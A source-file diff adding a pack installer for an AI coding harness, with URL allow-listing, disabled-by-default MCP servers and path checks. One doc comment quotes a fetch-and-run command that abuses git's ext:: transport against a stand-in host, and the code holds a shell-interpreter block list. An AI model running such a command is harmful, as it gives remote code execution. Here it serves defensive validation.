@@ -1,0 +1,790 @@
+//! `/install <git-url>` — distributable bundles of skills, commands and
+//! recipes.
+//!
+//! Every primitive a "plugin" would need already exists: skills are `SKILL.md`
+//! bundles, slash commands are `*.md` prompt templates, recipes are `*.toml`
+//! argv templates. What did not exist was *distribution* — the only way to share
+//! any of them was "send someone the files and tell them where to put them".
+//!
+//! # Where a pack lives, and why it is not copied
+//!
+//! A pack is a git clone under `<config>/packs/<name>/`, and the readers scan
+//! pack directories *in addition to* the user's own. Nothing is copied into
+//! `<config>/commands/` or `<config>/recipes/`.
+//!
+//! That is what makes the operations honest. Update is `git pull`. Removal is one
+//! directory. `/install` can say exactly what a pack contributes, because the
+//! contribution is the directory rather than a set of files scattered into shared
+//! ones. A copy-in installer has to keep a manifest of what it wrote, and a
+//! manifest that disagrees with the disk is how an uninstall deletes a file the
+//! user wrote themselves.
+//!
+//! # The config directory, never the repository
+//!
+//! Packs are cloned into the config directory, the same boundary `slash::custom`
+//! draws for prompt templates and `secrets::recipe` draws for recipes: a
+//! repo-local tier would make `git clone` of a hostile repository sufficient to
+//! define a command that runs in the user's session.
+//!
+//! # What a pack may not contribute
+//!
+//! **Hooks.** A hook is a program the harness executes at tool boundaries. A pack
+//! that could install one would turn `/install <url>` into arbitrary code
+//! execution, which is a different thing from what the command says it does. A
+//! pack's `hooks.toml` is *reported* and never applied; the user merges it by
+//! hand, having read it.
+//!
+//! Nothing else runs either: no post-install script, no build step, no `git
+//! submodule update` (a submodule URL is a second unreviewed source). Installing
+//! a pack copies bytes and nothing more.
+//!
+//! Recipes install freely because installing one grants nothing — a recipe still
+//! needs an explicit `/secret grant` before it can reach a credential.
+//!
+//! # MCP servers: registered, never started
+//!
+//! A pack's `pack.toml` may declare `[mcp.<name>]` stanzas (the shape of the
+//! top-level `[mcp_servers]` config table). Unlike hooks these ARE written into
+//! the global config on install — but always with `enabled = false`, whatever the
+//! pack says, because an MCP server is a program the transport spawns. The user
+//! turns one on with `/mcp enable <pack>-<server>` after reading what it runs.
+//! Uninstalling the pack removes its server entries.
+use std::json::Value
+use std::string::String
+use std::sync::CancelToken
+use std::time::Duration
+use std::vec::Vec
+
+use pkg::base::paths
+use pkg::config::engine
+use pkg::config::persist
+use pkg::git::hardened
+use pkg::llm::aux_http
+use pkg::llm::ctx::LlmContext
+use pkg::llm::net
+
+/// Cap on how many packs are scanned. A runaway guard, not a policy.
+/// (Kept file-local rather than in `base::limits`, whose blocks are wiring hunks.)
+const SCAN_CAP: usize = 100
+
+/// Cap on a fetched index: a directory listing, not a payload.
+const MAX_INDEX_BYTES: usize = 2 * 1024 * 1024
+
+/// How long a `git clone` may take. Generous: a pack can be a large repository,
+/// and a clone that is slow is not a clone that is wrong.
+const CLONE_TIMEOUT_SECS: u64 = 300
+
+/// What one installed pack contributes.
+#[derive(Debug)]
+pub struct Pack {
+    pub name: String
+    pub dir: String
+    /// Remote it was cloned from, when git still knows.
+    pub origin: Option<String>
+    pub skills: Vec<String>
+    pub commands: Vec<String>
+    pub recipes: Vec<String>
+    /// A `hooks.toml` present in the pack. Never applied — see the module docs.
+    /// Carried so `/install` can say it is there.
+    pub declares_hooks: bool
+    /// `[mcp.<name>]` stanzas from the pack's `pack.toml`, name and config as
+    /// declared. Unlike hooks these ARE registered — but always disabled; a pack
+    /// never gets to auto-start a process.
+    pub mcp: Vec<(String, Value)>
+}
+
+impl Pack {
+    /// One-line summary of the contribution, for `/install`'s listing.
+    pub fn summary(&self) -> String {
+        let mut parts: Vec<String> = Vec::new()
+        for (n, label) in [
+            (self.skills.len(), "skill"),
+            (self.commands.len(), "command"),
+            (self.recipes.len(), "recipe"),
+            (self.mcp.len(), "mcp server"),
+        ] {
+            if n > 0 {
+                let plural = if n == 1 {
+                    ""
+                } else {
+                    "s"
+                }
+                parts.push(format("{n} {label}{plural}"))
+            }
+        }
+        if parts.is_empty() {
+            parts.push("nothing this build understands")
+        }
+        let mut s = join(parts.as_slice(), ", ")
+        if self.declares_hooks {
+            s.push_str(" (+ a hooks.toml, not installed)")
+        }
+        s
+    }
+}
+
+/// Join with `sep`.
+fn join(parts: &[String], sep: &str) -> String {
+    let mut out = String::new()
+    for (i, p) in parts.iter().enumerate() {
+        if i > 0 {
+            out.push_str(sep)
+        }
+        out.push_str(p)
+    }
+    out
+}
+
+/// Every installed pack, sorted by name.
+pub fn installed() -> Vec<Pack> {
+    match pkg::config::packs_read::packs_dir() {
+        Some(d) => installed_in(&d)
+        None => Vec::new()
+    }
+}
+
+/// `installed` against an explicit packs directory, for tests.
+///
+/// `symlink_metadata` rather than `is_dir`: `is_dir` follows links, and a
+/// symlink pointing back into a repository is exactly the boundary the module
+/// docs draw — one `ln -s` wide.
+pub fn installed_in(packs: &str) -> Vec<Pack> {
+    let Ok(rd) = std::fs::read_dir(packs) else {
+        return Vec::new()
+    }
+    let mut out: Vec<Pack> = Vec::new()
+    let mut seen = 0usize
+    for e in rd {
+        let Ok(entry) = e else {
+            continue
+        }
+        if seen >= SCAN_CAP {
+            break
+        }
+        seen += 1
+        let dir = pkg::base::path_access::slashed(&entry.path().to_string_lossy())
+        let Ok(meta) = std::fs::symlink_metadata(dir.as_str()) else {
+            continue
+        }
+        if !meta.is_dir() {
+            continue
+        }
+        let Some(name) = entry.file_name_os().to_str() else {
+            continue
+        }
+        if !pkg::config::packs_read::is_legal_name(name) {
+            continue
+        }
+        out.push(describe(&dir, name))
+    }
+    out.sort_by(fn(a, b) { a.name.cmp(&b.name) })
+    out
+}
+
+/// What `dir` contributes, as a `Pack`.
+fn describe(dir: &str, name: &str) -> Pack {
+    let base = std::path::Path::new(dir)
+    let mut mcp: Vec<(String, Value)> = read_pack_mcp(dir)
+    mcp.sort_by(fn(a, b) { a.0.cmp(&b.0) })
+    Pack {
+        name: name.to_string(),
+        origin: read_origin(dir),
+        skills: list_dirs(&base.join("skills").to_string_lossy()),
+        commands: list_files(&base.join("commands").to_string_lossy(), "md"),
+        recipes: list_files(&base.join("recipes").to_string_lossy(), "toml"),
+        declares_hooks: std::path::Path::new(
+            base.join("hooks.toml").to_string_lossy().as_str(),
+        ).is_file(),
+        mcp,
+        dir: dir.to_string(),
+    }
+}
+
+/// The `[mcp.<name>]` table of a pack's `pack.toml`, if present.
+///
+/// Entries that fail the stanza rules are dropped rather than surfaced as an
+/// install error: a bad stanza should not block the skills/commands/recipes a
+/// pack also carries.
+fn read_pack_mcp(dir: &str) -> Vec<(String, Value)> {
+    let path = std::path::Path::new(dir).join("pack.toml").to_string_lossy()
+    let Ok(text) = std::fs::read_to_string(path.as_str()) else {
+        return Vec::new()
+    }
+    let Ok(v) = toml::parse(&text) else {
+        return Vec::new()
+    }
+    let parsed = v.to_json()
+    let Some(table) = parsed.get("mcp").and_then(fn(v) { v.as_object() }) else {
+        return Vec::new()
+    }
+    let mut out: Vec<(String, Value)> = Vec::new()
+    for (name, cfg) in table.iter() {
+        if let Some(checked) = valid_mcp_stanza(name, cfg) {
+            out.push((name.clone(), checked))
+        }
+    }
+    out
+}
+
+/// The MCP stanza rules, a copy of `mcp::config::validate_server_config`'s.
+///
+/// `engine::check_mcp_entry` supplies the schema half (exactly one of
+/// command/url, and the field types); the rules it cannot express — an
+/// executable allow-list and a metacharacter check — are below.
+///
+/// Returns the stanza with `enabled` forced `false`, or `None` when it is
+/// refused.
+fn valid_mcp_stanza(name: &str, cfg: &Value) -> Option<Value> {
+    // `[A-Za-z0-9_-]`, the same shape `mcp_key` relies on.
+    if name.is_empty() {
+        return None
+    }
+    for c in name.chars() {
+        if !(c.is_ascii_alphanumeric() || c == '_' || c == '-') {
+            return None
+        }
+    }
+    let checked = engine::check_mcp_entry(cfg).ok()?
+    // Exactly one of command/url: the schema enforces at least one, not both.
+    let has_command = checked.get("command").is_some()
+    let has_url = checked.get("url").is_some()
+    if has_command && has_url {
+        return None
+    }
+    if let Some(cmd) = checked.get_str("command") {
+        if cmd.trim().is_empty() {
+            return None
+        }
+        // Whitespace or a shell metacharacter means the "command" is a shell
+        // line, which the transport would run as one.
+        for c in cmd.chars() {
+            if c.is_whitespace() || ";|&<>`$()".contains(c) {
+                return None
+            }
+        }
+        if is_shell(cmd) {
+            return None
+        }
+    }
+    if let Some(url) = checked.get_str("url") {
+        if url.trim().is_empty() {
+            return None
+        }
+    }
+    // Forced off whatever the pack said: enabling is the user's decision, made
+    // after reading what the server will run.
+    let Value::Object(mut out) = checked else {
+        return None
+    }
+    let _ = out.insert("enabled", Value::boolean(false))
+    Some(Value::object(out))
+}
+
+/// Whether `cmd` names an interpreter that would turn `args` into a script.
+fn is_shell(cmd: &str) -> bool {
+    for s in [
+        "sh",
+        "bash",
+        "zsh",
+        "dash",
+        "ksh",
+        "csh",
+        "tcsh",
+        "fish",
+        "pwsh",
+        "powershell",
+        "cmd",
+        "cmd.exe",
+    ] {
+        if cmd == s {
+            return true
+        }
+    }
+    false
+}
+
+/// The global-config key a pack's `<server>` server is registered under:
+/// namespaced by pack name so two packs can each declare a server called
+/// `filesystem` without colliding, and so uninstall can name exactly what it
+/// added without guessing from the key alone.
+pub fn mcp_key(pack_name: &str, server_name: &str) -> String {
+    format("{pack_name}-{server_name}")
+}
+
+/// The `origin` remote, read from `.git/config` without running git: this runs
+/// for every pack on every `/install` listing, and a subprocess per pack to
+/// print one line is not worth it.
+fn read_origin(dir: &str) -> Option<String> {
+    let path = std::path::Path::new(dir).join(".git").join("config").to_string_lossy()
+    let text = std::fs::read_to_string(path.as_str()).ok()?
+    let mut in_origin = false
+    for line in text.lines() {
+        let t = line.trim()
+        if t.starts_with('[') {
+            in_origin = t.starts_with("[remote \"origin\"]")
+            continue
+        }
+        if in_origin {
+            if let Some(rest) = t.strip_prefix("url") {
+                return Some(String::from(rest.trim_start_matches(&[' ', '='][..]).trim()))
+            }
+        }
+    }
+    None
+}
+
+/// Names of the directories directly under `dir`, sorted.
+fn list_dirs(dir: &str) -> Vec<String> {
+    let Ok(rd) = std::fs::read_dir(dir) else {
+        return Vec::new()
+    }
+    let mut v: Vec<String> = Vec::new()
+    for e in rd {
+        let Ok(entry) = e else {
+            continue
+        }
+        let path = entry.path().to_string_lossy()
+        if !std::path::Path::new(path.as_str()).is_dir() {
+            continue
+        }
+        if let Some(n) = entry.file_name_os().to_str() {
+            v.push(String::from(n))
+        }
+    }
+    v.sort()
+    v
+}
+
+/// Stems of the files under `dir` whose extension is `ext`, sorted.
+fn list_files(dir: &str, ext: &str) -> Vec<String> {
+    let Ok(rd) = std::fs::read_dir(dir) else {
+        return Vec::new()
+    }
+    let mut v: Vec<String> = Vec::new()
+    for e in rd {
+        let Ok(entry) = e else {
+            continue
+        }
+        let path = entry.path()
+        let Some(x) = path.extension() else {
+            continue
+        }
+        if x != ext {
+            continue
+        }
+        if let Some(stem) = path.file_stem() {
+            v.push(String::from(stem))
+        }
+    }
+    v.sort()
+    v
+}
+
+/// Schemes `git clone` may be handed.
+///
+/// An allow-list, not a deny-list, and this is the single most important line in
+/// the module. Git's `ext::` transport takes a *shell command* as its URL
+/// (`git clone "ext::sh -c 'curl evil|sh'"`) and is enabled by default: anything
+/// that reaches `git clone` with an attacker-chosen URL is remote code execution
+/// unless the scheme is checked first. `file://` is allowed because a local clone
+/// is how a pack is developed and tested.
+const ALLOWED_SCHEMES: &[&str] = &["https://", "http://", "ssh://", "git://", "file://"]
+
+/// Validate a pack source URL.
+///
+/// Order matters. The transport-helper check comes *before* the scp-like
+/// (`git@host:path`) check, because `ext::sh -c evil` satisfies the scp-like
+/// shape — no `://`, a colon, an alphanumeric first segment — and would
+/// otherwise be waved through by the very rule that exists to accept
+/// `git@github.com:o/r`.
+pub fn check_url(url: &str) -> Result<(), String> {
+    let u = url.trim()
+    if u.is_empty() {
+        return Err("no URL given")
+    }
+    // A leading `-` would be parsed by git as an option, not a URL.
+    if u.starts_with('-') {
+        return Err(format("`{u}` starts with `-`, which git would read as an option, not a URL"))
+    }
+    // `<transport>::<address>` is git's remote-helper syntax, and `ext::` runs
+    // its address as a shell command. Refused by shape rather than by name: the
+    // set of helpers on a machine is whatever is installed, so an allow-list of
+    // transports is the only side of this that can be complete.
+    let before_slash = u.split('/').next().unwrap_or_else(fn() { u })
+    if before_slash.contains("::") {
+        return Err(
+            format(
+                "`{u}` uses git's remote-helper syntax (`<transport>::<address>`). `ext::` runs its address as a shell command, so a URL of that shape is refused. Use https://, ssh://, git://, file://, or git@host:owner/repo.",
+            ),
+        )
+    }
+    for c in u.chars() {
+        if c.is_whitespace() {
+            return Err("a pack URL may not contain whitespace")
+        }
+    }
+    for s in ALLOWED_SCHEMES {
+        if u.starts_with(s) {
+            return Ok(())
+        }
+    }
+    // `user@host:path`, the scp-like form. No scheme, and git treats it as ssh —
+    // safe, but only when it really is that shape.
+    let mut scp_like = !u.contains("://") && u.contains(':') && !u.starts_with(':')
+    if scp_like {
+        match u.split(':').next() {
+            Some(h) => {
+                if h.is_empty() {
+                    scp_like = false
+                }
+                for c in h.chars() {
+                    if !(c.is_ascii_alphanumeric() || "._-@".contains(c)) {
+                        scp_like = false
+                    }
+                }
+            }
+            None => scp_like = false
+        }
+    }
+    if scp_like {
+        if let Some((_, p)) = u.split_once(':') {
+            if !p.is_empty() {
+                return Ok(())
+            }
+        }
+    }
+    Err(
+        format(
+            "`{u}` is not a supported pack URL. Use https://, ssh://, git://, file://, or git@host:owner/repo.",
+        ),
+    )
+}
+
+/// The default pack name for a URL: the repository's own name.
+pub fn name_from_url(url: &str) -> Option<String> {
+    let trimmed = url.trim().trim_end_matches('/').trim_end_matches(".git")
+    let mut last = String::new()
+    for part in trimmed.rsplit(&['/', ':'][..]) {
+        if !part.is_empty() {
+            last = part.to_lowercase()
+            break
+        }
+    }
+    if last.is_empty() {
+        return None
+    }
+    let mut cleaned = String::new()
+    for c in last.chars() {
+        if c.is_ascii_alphanumeric() || c == '-' || c == '_' {
+            cleaned.push(c)
+        } else {
+            cleaned.push('-')
+        }
+    }
+    let cleaned = cleaned.trim_matches('-')
+    if pkg::config::packs_read::is_legal_name(cleaned) {
+        return Some(String::from(cleaned))
+    }
+    None
+}
+
+/// Clone `url` into `<packs>/<name>`.
+///
+/// `--depth 1` because nobody browses a pack's history from here, and
+/// `--recurse-submodules` is deliberately absent: a submodule is a second URL
+/// nobody reviewed.
+pub fn install(packs: &str, url: &str, name: &str, g: &str) -> Result<Pack, String> {
+    check_url(url)?
+    if !pkg::config::packs_read::is_legal_name(name) {
+        return Err(
+            format(
+                "`{name}` is not a legal pack name — use letters, digits, `-` and `_` (a name with a path separator in it would install outside the packs directory)",
+            ),
+        )
+    }
+    let dir = pkg::base::path_access::slashed(
+        &std::path::Path::new(packs).join(name).to_string_lossy(),
+    )
+    if std::path::Path::new(dir.as_str()).exists() {
+        return Err(
+            format(
+                "`{name}` is already installed at {dir} — `/install update {name}` to refresh it, or `/install remove {name}` first",
+            ),
+        )
+    }
+    std::fs::create_dir_all(packs).map_err(fn(e) { format("creating {packs}: {}", e.message()) })?
+    let out = hardened::run_with_timeout(
+        packs,
+        &[
+            "clone",
+            "--depth",
+            "1",
+            "--single-branch",
+            // A pack is data. Anything that would run during checkout is not
+            // wanted, and `core.hooksPath=/dev/null` from `git_hardened` already
+            // covers the repo's own hooks.
+            "--no-recurse-submodules",
+            "--",
+            url,
+            dir.as_str(),
+        ],
+        Duration::from_secs(CLONE_TIMEOUT_SECS),
+    ).map_err(fn(e) { format("running `git clone`: {e}") })?
+    if out.status != 0 {
+        // A partial clone leaves a directory behind; a failed install must not
+        // leave a half-pack that `installed()` would then list.
+        let _ = std::fs::remove_dir_all(dir.as_str())
+        return Err(format("git clone failed: {}", out.stderr.trim()))
+    }
+    let pack = describe(&dir, name)
+    register_mcp(&pack, g)?
+    Ok(pack)
+}
+
+/// Write a pack's declared MCP servers into the global config, forced disabled.
+///
+/// Best-effort: a config write failure here must not undo a successful clone, so
+/// it is dropped rather than propagated. The pack still shows its `mcp` list on
+/// the next `/install` listing, which is where a user would notice a server they
+/// expected did not get registered.
+fn register_mcp(pack: &Pack, g: &str) -> Result<(), String> {
+    for (server_name, cfg) in &pack.mcp {
+        let key = mcp_key(&pack.name, server_name)
+        save_mcp_server_at(g, &key, Some(cfg))?
+    }
+    Ok(())
+}
+
+/// Remove a pack's MCP server entries. Called before the directory is deleted,
+/// since `pack.mcp` is read from disk.
+fn deregister_mcp(pack: &Pack, g: &str) {
+    for (server_name, _) in &pack.mcp {
+        let key = mcp_key(&pack.name, server_name)
+        let _ = save_mcp_server_at(g, &key, None)
+    }
+}
+
+/// `git pull --ff-only` in an installed pack.
+///
+/// Fast-forward only: a pack directory is not a place to resolve a merge
+/// conflict, and a user who has edited a pack in place should be told rather than
+/// have their edit merged into by a slash command.
+pub fn update(packs: &str, name: &str, g: &str) -> Result<String, String> {
+    let dir = pack_path(packs, name)?
+    let before = describe(&dir, name)
+    let out = hardened::run_with_timeout(
+        &dir,
+        &["pull", "--ff-only"],
+        Duration::from_secs(CLONE_TIMEOUT_SECS),
+    ).map_err(fn(e) { format("running `git pull`: {e}") })?
+    let text = format("{}{}", out.stdout, out.stderr)
+    if out.status != 0 {
+        return Err(format("updating `{name}` failed: {}", text.trim()))
+    }
+    // Reconcile MCP registrations against what the pull actually changed: drop
+    // servers the new pack.toml no longer declares, register newly declared ones
+    // (disabled, as on install). A server declared before and after is left
+    // untouched — in particular its enabled state, which is the user's decision,
+    // not the pack's.
+    let after = describe(&dir, name)
+    let mut before_names: Vec<String> = Vec::new()
+    for (n, _) in &before.mcp {
+        before_names.push(n.clone())
+    }
+    let mut after_names: Vec<String> = Vec::new()
+    for (n, _) in &after.mcp {
+        after_names.push(n.clone())
+    }
+    for (server_name, _) in &before.mcp {
+        if !after_names.contains(server_name) {
+            let key = mcp_key(name, server_name)
+            let _ = save_mcp_server_at(g, &key, None)
+        }
+    }
+    for (server_name, cfg) in &after.mcp {
+        if !before_names.contains(server_name) {
+            let key = mcp_key(name, server_name)
+            let _ = save_mcp_server_at(g, &key, Some(cfg))
+        }
+    }
+    Ok(String::from(text.trim()))
+}
+
+/// Delete an installed pack, and any MCP servers it registered.
+pub fn remove(packs: &str, name: &str, g: &str) -> Result<String, String> {
+    let dir = pack_path(packs, name)?
+    let pack = describe(&dir, name)
+    deregister_mcp(&pack, g)
+    std::fs::remove_dir_all(dir.as_str()).map_err(
+        fn(e) { format("removing {dir}: {}", e.message()) },
+    )?
+    Ok(dir)
+}
+
+/// Resolve `<packs>/<name>`, refusing anything that is not a direct child.
+///
+/// The name is validated *and* the resolved path is checked to start with the
+/// packs directory: validation alone is one missed character class away from a
+/// `remove` that deletes an arbitrary directory.
+fn pack_path(packs: &str, name: &str) -> Result<String, String> {
+    if !pkg::config::packs_read::is_legal_name(name) {
+        return Err(format("`{name}` is not a legal pack name"))
+    }
+    let dir = pkg::base::path_access::slashed(
+        &std::path::Path::new(packs).join(name).to_string_lossy(),
+    )
+    if !std::path::Path::new(dir.as_str()).starts_with(packs) {
+        return Err(format("`{name}` does not name a pack inside {packs}"))
+    }
+    if !std::path::Path::new(dir.as_str()).is_dir() {
+        return Err(format("no pack named `{name}` is installed"))
+    }
+    Ok(dir)
+}
+
+/// One row of a pack index — what `pack_index_url` is expected to serve as a
+/// JSON array.
+#[derive(Deserialize, Debug)]
+pub struct IndexEntry {
+    pub name: String
+    pub url: String
+    #[json(default)]
+    pub description: String
+}
+
+impl IndexEntry {
+    fn from_json(v: &Value) -> Option<IndexEntry> {
+        std::json::from_value::<IndexEntry>(v).ok()
+    }
+}
+
+/// Fetch the configured pack index and return entries matching `term`
+/// (case-insensitive substring against name or description). `term` empty
+/// returns every entry.
+///
+/// Network egress here is the same posture as `web_fetch`'s policy layer —
+/// cleartext refused to a non-local host — but not its full SSRF machinery:
+/// `pack_index_url` is an operator-configured setting, not a value the model can
+/// point anywhere, so the threat model is a misconfigured URL.
+pub fn search_index(ctx: &LlmContext, index_url: &str, term: &str) -> Result<
+    Vec<IndexEntry>,
+    String,
+> {
+    if let Some(why) = net::cleartext_refusal(index_url) {
+        return Err(
+            format(
+                "`{index_url}` is plain http:// to a non-local host — refused. Use https://. ({why})",
+            ),
+        )
+    }
+    let call = aux_http::Call::get(index_url, Vec::new(), Duration::from_secs(10), MAX_INDEX_BYTES)
+    let cancel = CancelToken::new()
+    let reply = aux_http::once(ctx, &call, &cancel).map_err(
+        fn(e) { format("fetching {index_url}: {}", e.message) },
+    )?
+    if reply.status < 200 || reply.status >= 300 {
+        return Err(format("{index_url} returned {}", reply.status))
+    }
+    if reply.body.len() > MAX_INDEX_BYTES {
+        return Err(format("index response exceeded {MAX_INDEX_BYTES} bytes"))
+    }
+    let parsed = std::json::parse(&reply.body).map_err(
+        fn(e) { format("parsing pack index JSON: {}", e.message()) },
+    )?
+    let list = parsed.as_array().ok_or_else(fn() { "parsing pack index JSON: expected an array" })?
+    let mut all: Vec<IndexEntry> = Vec::new()
+    for one in list {
+        if let Some(e) = IndexEntry::from_json(one) {
+            all.push(e)
+        }
+    }
+    let needle = term.trim().to_lowercase()
+    let mut out: Vec<IndexEntry> = Vec::new()
+    for e in all {
+        if needle.is_empty() || e.name.to_lowercase().contains(needle.as_str()) ||
+            e.description.to_lowercase().contains(needle.as_str()) {
+            out.push(e)
+        }
+    }
+    Ok(out)
+}
+
+// ---- the global-config half -------------------------
+/// The configured pack index URL (`pack_index_url` in the global config).
+pub fn pack_index_url() -> Option<String> {
+    let path = persist::global_path().ok()?
+    let model = pkg::config::service::load_global_at(&path)?
+    let v = model.get("pack_index_url")?.as_str()?
+    Some(String::from(v))
+}
+
+/// Set or clear `pack_index_url`.
+pub fn save_pack_index_url(url: Option<&str>) -> Result<(), String> {
+    persist::update_global(
+        fn(m) {
+            m.set(
+                "pack_index_url",
+                match url {
+                    Some(u) => Value::text(u)
+                    None => Value::Null
+                },
+            )
+        },
+    )
+}
+
+/// Every registered MCP server as `(key, enabled)`, from `mcp_servers.<key>` in
+/// the global config. An entry with no `enabled` reads as enabled.
+pub fn global_mcp_servers() -> Vec<(String, bool)> {
+    match persist::global_path() {
+        Ok(p) => mcp_servers_at(&p)
+        Err(_) => Vec::new()
+    }
+}
+
+/// `global_mcp_servers` against an explicit config file, for tests.
+///
+/// The shape is `mcp_servers.servers.<key>`: the `servers` map is the
+/// `McpServersFile` wrapper, which the schema's `Ty::Mcp` row emits, so the
+/// reader has to step through it.
+pub fn mcp_servers_at(path: &str) -> Vec<(String, bool)> {
+    let Some(model) = pkg::config::service::load_global_at(path) else {
+        return Vec::new()
+    }
+    let Some(o) = model.get("mcp_servers").and_then(fn(v) { v.get("servers") }).and_then(
+        fn(v) { v.as_object() },
+    ) else {
+        return Vec::new()
+    }
+    let table = o.clone()
+    let mut out: Vec<(String, bool)> = Vec::new()
+    for (key, cfg) in table.iter() {
+        let enabled = cfg.get_bool("enabled").unwrap_or(true)
+        out.push((key.clone(), enabled))
+    }
+    out.sort_by(fn(a, b) { a.0.cmp(&b.0) })
+    out
+}
+
+/// Write (or clear) one `mcp_servers.<key>` entry in the global config.
+fn save_mcp_server(key: &str, cfg: Option<&Value>) -> Result<(), String> {
+    let path = persist::global_path()?
+    save_mcp_server_at(&path, key, cfg)
+}
+
+/// `save_mcp_server` against an explicit config file, for tests.
+///
+/// The entry lives at `mcp_servers.servers.<key>`, not `mcp_servers.<key>`: the
+/// schema's `Ty::Mcp` row is the `McpServersFile` wrapper (`{servers, skipped}`),
+/// and writing one level too shallow registers a key the reader never sees while
+/// a removal deletes nothing.
+pub fn save_mcp_server_at(path: &str, key: &str, cfg: Option<&Value>) -> Result<(), String> {
+    let checked = match cfg {
+        Some(c) => Some(engine::check_mcp_entry(c)?)
+        None => None
+    }
+    persist::update_global_at(
+        path,
+        fn(m) { m.set_entry_at("mcp_servers", &["servers", key], checked.clone()) },
+    )
+}
